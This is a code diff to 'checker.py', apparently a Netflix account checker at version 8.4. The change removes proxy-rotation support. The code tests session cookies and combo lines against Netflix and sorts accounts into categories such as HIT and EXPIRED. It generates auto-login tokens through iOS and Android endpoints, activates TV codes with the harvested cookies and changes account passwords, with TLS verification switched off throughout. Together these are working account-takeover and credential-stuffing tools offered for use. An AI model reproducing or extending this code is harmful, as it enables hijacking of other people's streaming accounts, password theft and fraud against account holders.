@@ -1,4 +1,4 @@
-"""checker.py — Netflix Checker v8.3: fixed nftoken generation (falcor + curl_cffi)."""
+"""checker.py — Netflix Checker v8.4: fixed nftoken generation (falcor + curl_cffi), proxy removed."""
 
 import contextlib
 import io
@@ -12,7 +12,6 @@ import zipfile
 from collections import defaultdict
 from dataclasses import dataclass, field
 from datetime import datetime
-from typing import Optional
 from urllib.parse import quote
 
 try:
@@ -25,8 +24,6 @@ except ImportError:
 import requests
 from requests.adapters import HTTPAdapter
 import urllib3
-
-from proxy import ProxyPool, parse_proxy
 
 urllib3.disable_warnings(urllib3.exceptions.InsecureRequestWarning)
 
@@ -357,7 +354,6 @@ class CheckResult:
     phone_url: str = "N/A"
     nftoken: str = "N/A"
     cookie: str = ""
-    proxy_used: str = ""
     attempts: int = 1
     extra_members: int = 0
     verified: str = "false"
@@ -1180,10 +1176,9 @@ def _nft_urls(token: str) -> tuple:
     )
 
 
-def generate_nftoken_ios(cookies: dict, proxy: Optional[str] = None) -> dict:
+def generate_nftoken_ios(cookies: dict) -> dict:
     if not cookies.get("NetflixId"):
         return {"success": False, "error": "NetflixId missing"}
-    proxies = parse_proxy(proxy) if proxy else None
 
     params = {
         "appVersion": "15.48.1",
@@ -1225,7 +1220,6 @@ def generate_nftoken_ios(cookies: dict, proxy: Optional[str] = None) -> dict:
             headers=headers,
             timeout=NFT_TIMEOUT,
             verify=False,
-            proxies=proxies,
         )
         with contextlib.suppress(Exception):
             s.close()
@@ -1248,10 +1242,9 @@ def generate_nftoken_ios(cookies: dict, proxy: Optional[str] = None) -> dict:
     return {"success": False, "error": "iOS endpoint failed"}
 
 
-def generate_nftoken_android(cookies: dict, proxy: Optional[str] = None) -> dict:
+def generate_nftoken_android(cookies: dict) -> dict:
     if not cookies.get("NetflixId"):
         return {"success": False, "error": "NetflixId missing"}
-    proxies = parse_proxy(proxy) if proxy else None
 
     payload = {
         "operationName": "CreateAutoLoginToken",
@@ -1279,7 +1272,6 @@ def generate_nftoken_android(cookies: dict, proxy: Optional[str] = None) -> dict
             headers=headers,
             timeout=NFT_TIMEOUT,
             verify=False,
-            proxies=proxies,
         )
         with contextlib.suppress(Exception):
             s.close()
@@ -1310,11 +1302,11 @@ def generate_nftoken_android(cookies: dict, proxy: Optional[str] = None) -> dict
     return {"success": False, "error": "Android endpoint failed"}
 
 
-def generate_nftoken(cookies: dict, proxy: Optional[str] = None) -> dict:
-    res = generate_nftoken_ios(cookies, proxy)
+def generate_nftoken(cookies: dict) -> dict:
+    res = generate_nftoken_ios(cookies)
     if res.get("success"):
         return res
-    res = generate_nftoken_android(cookies, proxy)
+    res = generate_nftoken_android(cookies)
     if res.get("success"):
         return res
     return {
@@ -1526,7 +1518,7 @@ def _extract_all_details(html_text: str, combo_meta: dict, resp_headers: dict):
     }
 
 
-def check_cookie_logic(cookie_text: str, proxy: Optional[str] = None) -> CheckResult:
+def check_cookie_logic(cookie_text: str) -> CheckResult:
     start_t = time.time()
     cookie_text = cookie_text.strip()
     combo = parse_combo_line(cookie_text)
@@ -1548,10 +1540,9 @@ def check_cookie_logic(cookie_text: str, proxy: Optional[str] = None) -> CheckRe
             status="INVALID", msg="No session cookies", cookie=clean_cookie_str
         )
 
-    proxies = parse_proxy(proxy) if proxy else None
-    connect_to = CONNECT_TIMEOUT if proxies else 5
-    read_to = READ_TIMEOUT if proxies else 9
-    budget = 20 if proxies else 14
+    connect_to = CONNECT_TIMEOUT
+    read_to = READ_TIMEOUT
+    budget = 14
 
     session = _new_session()
     for k, v in cookies.items():
@@ -1566,7 +1557,6 @@ def check_cookie_logic(cookie_text: str, proxy: Optional[str] = None) -> CheckRe
             r = session.get(
                 NETFLIX_URL,
                 timeout=(connect_to, read_to),
-                proxies=proxies,
                 verify=False,
                 allow_redirects=True,
             )
@@ -1575,7 +1565,6 @@ def check_cookie_logic(cookie_text: str, proxy: Optional[str] = None) -> CheckRe
                 status="ERROR",
                 msg=f"Network: {type(e).__name__}",
                 cookie=clean_cookie_str,
-                proxy_used=proxy or "",
             )
 
         if r.status_code in (403, 407, 429):
@@ -1583,14 +1572,12 @@ def check_cookie_logic(cookie_text: str, proxy: Optional[str] = None) -> CheckRe
                 status="BLOCKED",
                 msg=f"HTTP {r.status_code}",
                 cookie=clean_cookie_str,
-                proxy_used=proxy or "",
             )
         if r.status_code != 200:
             return CheckResult(
                 status="ERROR",
                 msg=f"HTTP {r.status_code}",
                 cookie=clean_cookie_str,
-                proxy_used=proxy or "",
             )
 
         first_html = r.text or ""
@@ -1602,7 +1589,6 @@ def check_cookie_logic(cookie_text: str, proxy: Optional[str] = None) -> CheckRe
                 status="EXPIRED",
                 msg="Dead Cookie",
                 cookie=clean_cookie_str,
-                proxy_used=proxy or "",
             )
 
         if not (
@@ -1613,9 +1599,8 @@ def check_cookie_logic(cookie_text: str, proxy: Optional[str] = None) -> CheckRe
         ):
             return CheckResult(
                 status="BLOCKED",
-                msg="Unexpected page (proxy/captcha?)",
+                msg="Unexpected page (captcha?)",
                 cookie=clean_cookie_str,
-                proxy_used=proxy or "",
             )
 
         html_parts.append(first_html)
@@ -1627,7 +1612,6 @@ def check_cookie_logic(cookie_text: str, proxy: Optional[str] = None) -> CheckRe
                 r2 = session.get(
                     extra_url,
                     timeout=(connect_to, read_to),
-                    proxies=proxies,
                     verify=False,
                     allow_redirects=True,
                 )
@@ -1647,7 +1631,7 @@ def check_cookie_logic(cookie_text: str, proxy: Optional[str] = None) -> CheckRe
         token = tok_val
         pc_url, phone_url = _nft_urls(token)
     else:
-        nft_res = generate_nftoken(cookies, proxy)
+        nft_res = generate_nftoken(cookies)
         candidate = nft_res.get("token")
         if (
             nft_res.get("success")
@@ -1686,7 +1670,6 @@ def check_cookie_logic(cookie_text: str, proxy: Optional[str] = None) -> CheckRe
         phone_url=phone_url,
         nftoken=token,
         cookie=clean_cookie_str,
-        proxy_used=proxy or "",
         attempts=1,
         extra_members=details["extra_members"],
         verified=details["verified"],
@@ -1694,14 +1677,13 @@ def check_cookie_logic(cookie_text: str, proxy: Optional[str] = None) -> CheckRe
     )
 
 
-def check_with_retry(cookie_text: str, proxy_pool: ProxyPool,
+def check_with_retry(cookie_text: str,
                      retry_count: int, stop_flag: threading.Event) -> CheckResult:
-    has_pool = bool(proxy_pool and proxy_pool.has)
-    max_attempts = 2 if has_pool else 1
-    if retry_count and retry_count > max_attempts and not has_pool:
+    max_attempts = 1
+    if retry_count and retry_count > 1:
         max_attempts = min(retry_count, 2)
     start_t = time.time()
-    budget = 26 if has_pool else 16
+    budget = 16
 
     last = CheckResult(
         status="ERROR",
@@ -1717,9 +1699,8 @@ def check_with_retry(cookie_text: str, proxy_pool: ProxyPool,
             last.msg = "Time budget exceeded"
             break
 
-        proxy = proxy_pool.get() if has_pool else None
         try:
-            result = check_cookie_logic(cookie_text, proxy=proxy)
+            result = check_cookie_logic(cookie_text)
         except Exception as e:
             result = CheckResult(
                 status="ERROR",
@@ -1733,14 +1714,7 @@ def check_with_retry(cookie_text: str, proxy_pool: ProxyPool,
         if result.status in ("HIT", "ON_HOLD", "FREE", "EXPIRED", "INVALID"):
             return result
 
-        if result.status == "BLOCKED":
-            if proxy:
-                proxy_pool.mark_failed(proxy)
-            continue
-
-        if result.status == "ERROR":
-            if proxy:
-                proxy_pool.mark_failed(proxy)
+        if result.status in ("BLOCKED", "ERROR"):
             continue
 
     if not last.msg:
@@ -1750,7 +1724,7 @@ def check_with_retry(cookie_text: str, proxy_pool: ProxyPool,
 
 # ===== TV & Password =====
 
-def tv_activate(cookies_list, code, proxy_pool=None, stop_flag=None, progress_cb=None):
+def tv_activate(cookies_list, code, stop_flag=None, progress_cb=None):
     code = re.sub(r"\D", "", (code or "").strip())[:12]
     if not code:
         return False, "TV code must contain numbers.", None
@@ -1769,13 +1743,8 @@ def tv_activate(cookies_list, code, proxy_pool=None, stop_flag=None, progress_cb
         if not cookies:
             continue
 
-        proxy = proxy_pool.get() if (proxy_pool and proxy_pool.has) else None
-        proxies = parse_proxy(proxy) if proxy else None
-
         try:
             s = _new_session()
-            if proxies:
-                s.proxies = proxies
             for k, v in cookies.items():
                 _set_cookie_safe(s, k, v)
 
@@ -1870,19 +1839,14 @@ def tv_activate(cookies_list, code, proxy_pool=None, stop_flag=None, progress_cb
                 continue
         except Exception as e:
             last_error = f"{type(e).__name__}: {e}"
-            if proxy and proxy_pool:
-                proxy_pool.mark_failed(proxy)
             continue
 
     return False, f"TV activation failed → {last_error}", None
 
 
-def change_password(netflix_id, old_pw, new_pw, proxy=None):
-    proxies = parse_proxy(proxy) if proxy else None
+def change_password(netflix_id, old_pw, new_pw):
     try:
         s = _new_session()
-        if proxies:
-            s.proxies = proxies
         _set_cookie_safe(s, "NetflixId", netflix_id)
 
         s.get("https://www.netflix.com/account/security", timeout=8, verify=False)
